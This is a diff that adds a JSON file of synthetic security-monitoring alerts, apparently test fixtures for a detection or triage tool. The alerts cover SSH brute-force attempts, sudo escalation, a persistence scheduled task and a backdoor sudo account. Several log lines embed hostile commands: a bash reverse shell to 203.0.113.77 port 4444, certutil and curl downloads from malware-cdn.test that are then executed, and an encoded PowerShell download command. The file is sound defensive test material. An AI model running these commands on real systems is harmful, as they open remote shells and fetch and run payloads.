@@ -1,0 +1,1183 @@
+[
+  {
+    "id": "ADD-001-E01",
+    "timestamp": "2026-11-02T08:00:01Z",
+    "rule": {
+      "level": 7,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.20",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "49100",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  2 08:00:01 web-prod-01 sshd[4101]: Failed password for admin from 203.0.113.20 port 49100 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-001-E02",
+    "timestamp": "2026-11-02T08:00:05Z",
+    "rule": {
+      "level": 7,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.20",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "49101",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  2 08:00:05 web-prod-01 sshd[4102]: Failed password for admin from 203.0.113.20 port 49101 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-001-E03",
+    "timestamp": "2026-11-02T08:00:09Z",
+    "rule": {
+      "level": 7,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.20",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "49102",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  2 08:00:09 web-prod-01 sshd[4103]: Failed password for admin from 203.0.113.20 port 49102 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-001-E04",
+    "timestamp": "2026-11-02T08:00:13Z",
+    "rule": {
+      "level": 7,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.20",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "49103",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  2 08:00:13 web-prod-01 sshd[4104]: Failed password for admin from 203.0.113.20 port 49103 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-001-E05",
+    "timestamp": "2026-11-02T08:00:17Z",
+    "rule": {
+      "level": 7,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.20",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "49104",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  2 08:00:17 web-prod-01 sshd[4105]: Failed password for admin from 203.0.113.20 port 49104 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-002-E01",
+    "timestamp": "2026-11-02T09:10:10Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for user jsmith",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "10.0.1.20",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "50100",
+      "dstport": "22",
+      "action": "failed",
+      "user": "jsmith"
+    },
+    "full_log": "Nov  2 09:10:10 web-prod-01 sshd[4101]: Failed password for jsmith from 10.0.1.20 port 50100 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-002-E02",
+    "timestamp": "2026-11-02T09:10:19Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for user jsmith",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "10.0.1.20",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "50101",
+      "dstport": "22",
+      "action": "failed",
+      "user": "jsmith"
+    },
+    "full_log": "Nov  2 09:10:19 web-prod-01 sshd[4102]: Failed password for jsmith from 10.0.1.20 port 50101 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-002-E03",
+    "timestamp": "2026-11-02T09:10:28Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for user jsmith",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "10.0.1.20",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "50102",
+      "dstport": "22",
+      "action": "failed",
+      "user": "jsmith"
+    },
+    "full_log": "Nov  2 09:10:28 web-prod-01 sshd[4103]: Failed password for jsmith from 10.0.1.20 port 50102 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-003-E01",
+    "timestamp": "2026-11-02T10:00:01Z",
+    "rule": {
+      "level": 7,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "198.51.100.30",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "51200",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  2 10:00:01 web-prod-01 sshd[4101]: Failed password for admin from 198.51.100.30 port 51200 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-003-E02",
+    "timestamp": "2026-11-02T10:00:06Z",
+    "rule": {
+      "level": 7,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "198.51.100.30",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "51201",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  2 10:00:06 web-prod-01 sshd[4102]: Failed password for admin from 198.51.100.30 port 51201 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-003-E03",
+    "timestamp": "2026-11-02T10:00:11Z",
+    "rule": {
+      "level": 7,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "198.51.100.30",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "51202",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  2 10:00:11 web-prod-01 sshd[4103]: Failed password for admin from 198.51.100.30 port 51202 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-003-E04",
+    "timestamp": "2026-11-02T10:00:16Z",
+    "rule": {
+      "level": 7,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "198.51.100.30",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "51203",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  2 10:00:16 web-prod-01 sshd[4104]: Failed password for admin from 198.51.100.30 port 51203 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-003-E05",
+    "timestamp": "2026-11-02T10:00:21Z",
+    "rule": {
+      "level": 7,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "198.51.100.30",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "51204",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  2 10:00:21 web-prod-01 sshd[4105]: Failed password for admin from 198.51.100.30 port 51204 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-003-E06",
+    "timestamp": "2026-11-02T10:00:30Z",
+    "rule": {
+      "level": 3,
+      "description": "sshd: Successful login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "198.51.100.30",
+      "dstip": "10.0.0.5",
+      "user": "admin",
+      "protocol": "TCP",
+      "srcport": "51205",
+      "dstport": "22",
+      "action": "success"
+    },
+    "full_log": "Nov  2 10:00:30 web-prod-01 sshd[4206]: Accepted password for admin from 198.51.100.30 port 51205 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-004-E01",
+    "timestamp": "2026-11-03T11:00:00Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "192.0.2.44",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "52300",
+      "dstport": "22",
+      "action": "failed",
+      "user": "admin"
+    },
+    "full_log": "Nov  3 11:00:00 web-prod-01 sshd[4101]: Failed password for admin from 192.0.2.44 port 52300 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-004-E02",
+    "timestamp": "2026-11-03T11:00:07Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for user oracle",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "192.0.2.44",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "52301",
+      "dstport": "22",
+      "action": "failed",
+      "user": "oracle"
+    },
+    "full_log": "Nov  3 11:00:07 web-prod-01 sshd[4102]: Failed password for oracle from 192.0.2.44 port 52301 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-004-E03",
+    "timestamp": "2026-11-03T11:00:14Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for user test",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "192.0.2.44",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "52302",
+      "dstport": "22",
+      "action": "failed",
+      "user": "test"
+    },
+    "full_log": "Nov  3 11:00:14 web-prod-01 sshd[4103]: Failed password for test from 192.0.2.44 port 52302 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-004-E04",
+    "timestamp": "2026-11-03T11:00:21Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for user guest",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "192.0.2.44",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "52303",
+      "dstport": "22",
+      "action": "failed",
+      "user": "guest"
+    },
+    "full_log": "Nov  3 11:00:21 web-prod-01 sshd[4104]: Failed password for guest from 192.0.2.44 port 52303 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-004-E05",
+    "timestamp": "2026-11-03T11:00:28Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for user webmaster",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "192.0.2.44",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "52304",
+      "dstport": "22",
+      "action": "failed",
+      "user": "webmaster"
+    },
+    "full_log": "Nov  3 11:00:28 web-prod-01 sshd[4105]: Failed password for webmaster from 192.0.2.44 port 52304 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-004-E06",
+    "timestamp": "2026-11-03T11:00:40Z",
+    "rule": {
+      "level": 3,
+      "description": "sshd: Successful login for user backup",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "192.0.2.44",
+      "dstip": "10.0.0.5",
+      "user": "backup",
+      "protocol": "TCP",
+      "srcport": "52310",
+      "dstport": "22",
+      "action": "success"
+    },
+    "full_log": "Nov  3 11:00:40 web-prod-01 sshd[4206]: Accepted password for backup from 192.0.2.44 port 52310 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-005-E01",
+    "timestamp": "2026-11-03T13:05:00Z",
+    "rule": {
+      "level": 3,
+      "description": "sshd: Successful login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "10.0.1.50",
+      "dstip": "10.0.0.5",
+      "user": "admin",
+      "protocol": "TCP",
+      "srcport": "53001",
+      "dstport": "22",
+      "action": "success"
+    },
+    "full_log": "Nov  3 13:05:00 web-prod-01 sshd[4201]: Accepted password for admin from 10.0.1.50 port 53001 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-006-E01",
+    "timestamp": "2026-11-03T14:22:10Z",
+    "rule": {
+      "level": 12,
+      "description": "sudo: User admin executed command as root",
+      "groups": [
+        "privilege_escalation"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.77",
+      "dstip": "10.0.0.5",
+      "user": "admin",
+      "process": "sudo",
+      "action": "privilege escalation"
+    },
+    "full_log": "Nov  3 14:22:10 web-prod-01 sudo: admin : TTY=pts/0 ; PWD=/var/www/html ; USER=root ; COMMAND=/bin/bash",
+    "decoder": {
+      "name": "sudo"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-007-E01",
+    "timestamp": "2026-11-03T03:15:00Z",
+    "rule": {
+      "level": 5,
+      "description": "sudo: User system executed command as root",
+      "groups": [
+        "privilege_escalation"
+      ]
+    },
+    "agent": {
+      "name": "db-prod-01",
+      "id": "002"
+    },
+    "data": {
+      "srcip": "10.0.0.50",
+      "dstip": "10.0.0.50",
+      "user": "system",
+      "process": "sudo",
+      "action": "privilege escalation"
+    },
+    "full_log": "Nov  3 03:15:00 db-prod-01 sudo: system : TTY=pts/0 ; PWD=/var/log ; USER=root ; COMMAND=/usr/bin/logrotate /etc/logrotate.conf",
+    "decoder": {
+      "name": "sudo"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-008-E01",
+    "timestamp": "2026-11-03T15:02:33Z",
+    "rule": {
+      "level": 10,
+      "description": "Suspicious process execution: bash",
+      "groups": [
+        "process_execution"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.77",
+      "dstip": "10.0.0.5",
+      "user": "root",
+      "process": "bash"
+    },
+    "full_log": "Nov  3 15:02:33 web-prod-01 auditd: type=EXECVE msg=audit(1762171353.118:902): argc=3 a0=\"bash\" a1=\"-c\" a2=\"bash -i >& /dev/tcp/203.0.113.77/4444 0>&1\"",
+    "decoder": {
+      "name": "auditd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-009-E01",
+    "timestamp": "2026-11-04T09:41:07Z",
+    "rule": {
+      "level": 10,
+      "description": "Suspicious process execution: powershell",
+      "groups": [
+        "process_execution"
+      ]
+    },
+    "agent": {
+      "name": "win-workstation-07",
+      "id": "004"
+    },
+    "data": {
+      "srcip": "10.0.2.15",
+      "dstip": "10.0.2.15",
+      "user": "mchen",
+      "process": "powershell.exe",
+      "pid": "7312"
+    },
+    "full_log": "Nov  4 09:41:07 win-workstation-07 Microsoft-Windows-PowerShell/Operational: powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+    "decoder": {
+      "name": "auditd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-010-E01",
+    "timestamp": "2026-11-04T10:15:52Z",
+    "rule": {
+      "level": 9,
+      "description": "Suspicious process execution: certutil",
+      "groups": [
+        "process_execution"
+      ]
+    },
+    "agent": {
+      "name": "win-workstation-07",
+      "id": "004"
+    },
+    "data": {
+      "srcip": "10.0.1.20",
+      "dstip": "10.0.2.15",
+      "user": "jsmith",
+      "process": "certutil.exe",
+      "pid": "8844"
+    },
+    "full_log": "Nov  4 10:15:52 win-workstation-07 Sysmon: certutil.exe -urlcache -split -f http://malware-cdn.test/p.exe C:\\Users\\Public\\p.exe",
+    "decoder": {
+      "name": "auditd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-011-E01",
+    "timestamp": "2026-11-04T11:00:05Z",
+    "rule": {
+      "level": 8,
+      "description": "Process execution: curl download",
+      "groups": [
+        "process_execution"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "192.0.2.99",
+      "dstip": "10.0.0.5",
+      "user": "deploy",
+      "process": "curl"
+    },
+    "full_log": "Nov  4 11:00:05 web-prod-01 auditd: type=EXECVE msg=audit(1762267205.330:1204): a0=\"curl\" a1=\"-s\" a2=\"http://malware-cdn.test/update.sh\" a3=\"-o\" a4=\"/tmp/.update.sh\"",
+    "decoder": {
+      "name": "auditd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-011-E02",
+    "timestamp": "2026-11-04T11:00:19Z",
+    "rule": {
+      "level": 8,
+      "description": "Process execution: chmod payload",
+      "groups": [
+        "process_execution"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "10.0.0.5",
+      "dstip": "10.0.0.5",
+      "user": "deploy",
+      "process": "chmod"
+    },
+    "full_log": "Nov  4 11:00:19 web-prod-01 auditd: type=EXECVE msg=audit(1762267219.011:1205): a0=\"chmod\" a1=\"+x\" a2=\"/tmp/.update.sh\"",
+    "decoder": {
+      "name": "auditd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-011-E03",
+    "timestamp": "2026-11-04T11:00:24Z",
+    "rule": {
+      "level": 10,
+      "description": "Suspicious process execution: /tmp/.update.sh",
+      "groups": [
+        "process_execution"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "10.0.0.5",
+      "dstip": "10.0.0.5",
+      "user": "deploy",
+      "process": "/tmp/.update.sh"
+    },
+    "full_log": "Nov  4 11:00:24 web-prod-01 auditd: type=EXECVE msg=audit(1762267224.402:1206): a0=\"/tmp/.update.sh\" a1=\"--silent\"",
+    "decoder": {
+      "name": "auditd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-012-E01",
+    "timestamp": "2026-11-04T02:47:11Z",
+    "rule": {
+      "level": 9,
+      "description": "Scheduled task created: WindowsUpdateSync",
+      "groups": [
+        "persistence"
+      ]
+    },
+    "agent": {
+      "name": "win-workstation-07",
+      "id": "004"
+    },
+    "data": {
+      "srcip": "10.0.1.20",
+      "dstip": "10.0.2.15",
+      "user": "jsmith",
+      "process": "schtasks.exe",
+      "pid": "2210"
+    },
+    "full_log": "Nov  4 02:47:11 win-workstation-07 Sysmon: schtasks.exe /create /tn WindowsUpdateSync /tr \"C:\\Windows\\Temp\\svchost.exe\" /sc minute /mo 30",
+    "decoder": {
+      "name": "auditd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-013-E01",
+    "timestamp": "2026-11-05T03:12:44Z",
+    "rule": {
+      "level": 8,
+      "description": "New user account created: svc-update",
+      "groups": [
+        "account_management"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "10.0.1.20",
+      "dstip": "10.0.0.5",
+      "user": "jsmith",
+      "process": "useradd"
+    },
+    "full_log": "Nov  5 03:12:44 web-prod-01 useradd: new user: name=svc-update, UID=1501, GID=1501",
+    "decoder": {
+      "name": "auditd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-013-E02",
+    "timestamp": "2026-11-05T03:13:02Z",
+    "rule": {
+      "level": 9,
+      "description": "Group membership change: svc-update added to sudo",
+      "groups": [
+        "account_management"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "10.0.1.20",
+      "dstip": "10.0.0.5",
+      "user": "jsmith",
+      "process": "usermod"
+    },
+    "full_log": "Nov  5 03:13:02 web-prod-01 usermod: add 'svc-update' to group 'sudo'",
+    "decoder": {
+      "name": "auditd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-014-E01",
+    "timestamp": "2026-11-05T04:31:19Z",
+    "rule": {
+      "level": 12,
+      "description": "File integrity alert: /etc/passwd modified",
+      "groups": [
+        "syscheck",
+        "rootcheck"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "10.0.0.5",
+      "dstip": "10.0.0.5",
+      "user": "root",
+      "process": "syscheckd"
+    },
+    "full_log": "Nov  5 04:31:19 web-prod-01 syscheckd: syscheck new file: '/etc/passwd' -> modified (sha256 changed)",
+    "decoder": {
+      "name": "auditd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-015-E01",
+    "timestamp": "2026-11-05T05:00:00Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for invalid user test",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.90",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "54400",
+      "dstport": "22",
+      "action": "failed",
+      "user": "test"
+    },
+    "full_log": "Nov  5 05:00:00 web-prod-01 sshd[4101]: Failed password for invalid user test from 203.0.113.90 port 54400 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-015-E02",
+    "timestamp": "2026-11-05T05:00:06Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for invalid user oracle",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.90",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "54401",
+      "dstport": "22",
+      "action": "failed",
+      "user": "oracle"
+    },
+    "full_log": "Nov  5 05:00:06 web-prod-01 sshd[4102]: Failed password for invalid user oracle from 203.0.113.90 port 54401 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-015-E03",
+    "timestamp": "2026-11-05T05:00:12Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for invalid user user",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.90",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "54402",
+      "dstport": "22",
+      "action": "failed",
+      "user": "user"
+    },
+    "full_log": "Nov  5 05:00:12 web-prod-01 sshd[4103]: Failed password for invalid user user from 203.0.113.90 port 54402 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-015-E04",
+    "timestamp": "2026-11-05T05:00:18Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for invalid user guest",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.90",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "54403",
+      "dstport": "22",
+      "action": "failed",
+      "user": "guest"
+    },
+    "full_log": "Nov  5 05:00:18 web-prod-01 sshd[4104]: Failed password for invalid user guest from 203.0.113.90 port 54403 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-015-E05",
+    "timestamp": "2026-11-05T05:00:24Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for invalid user operator",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.90",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "54404",
+      "dstport": "22",
+      "action": "failed",
+      "user": "operator"
+    },
+    "full_log": "Nov  5 05:00:24 web-prod-01 sshd[4105]: Failed password for invalid user operator from 203.0.113.90 port 54404 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-015-E06",
+    "timestamp": "2026-11-05T05:00:30Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login for invalid user support",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.90",
+      "dstip": "10.0.0.5",
+      "protocol": "TCP",
+      "srcport": "54405",
+      "dstport": "22",
+      "action": "failed",
+      "user": "support"
+    },
+    "full_log": "Nov  5 05:00:30 web-prod-01 sshd[4106]: Failed password for invalid user support from 203.0.113.90 port 54405 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-016-E01",
+    "timestamp": "2026-11-05T16:00:00Z",
+    "rule": {
+      "level": 5,
+      "description": "sshd: Failed login",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "protocol": "TCP",
+      "action": "failed"
+    },
+    "full_log": "Nov  5 16:00:00 web-prod-01 sshd[1501]: Failed password",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-017-E01",
+    "timestamp": "2026-11-06T02:30:14Z",
+    "rule": {
+      "level": 3,
+      "description": "sshd: Successful login for user admin",
+      "groups": [
+        "authentication"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.66",
+      "dstip": "10.0.0.5",
+      "user": "admin",
+      "protocol": "TCP",
+      "srcport": "55100",
+      "dstport": "22",
+      "action": "success"
+    },
+    "full_log": "Nov  6 02:30:14 web-prod-01 sshd[4201]: Accepted password for admin from 203.0.113.66 port 55100 ssh2",
+    "decoder": {
+      "name": "sshd"
+    },
+    "location": "wazuh-agent"
+  },
+  {
+    "id": "ADD-017-E02",
+    "timestamp": "2026-11-06T02:30:41Z",
+    "rule": {
+      "level": 12,
+      "description": "sudo: User admin executed command as root",
+      "groups": [
+        "privilege_escalation"
+      ]
+    },
+    "agent": {
+      "name": "web-prod-01",
+      "id": "001"
+    },
+    "data": {
+      "srcip": "203.0.113.66",
+      "dstip": "10.0.0.5",
+      "user": "admin",
+      "process": "sudo",
+      "action": "privilege escalation"
+    },
+    "full_log": "Nov  6 02:30:41 web-prod-01 sudo: admin : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/whoami && /bin/bash",
+    "decoder": {
+      "name": "sudo"
+    },
+    "location": "wazuh-agent"
+  }
+]
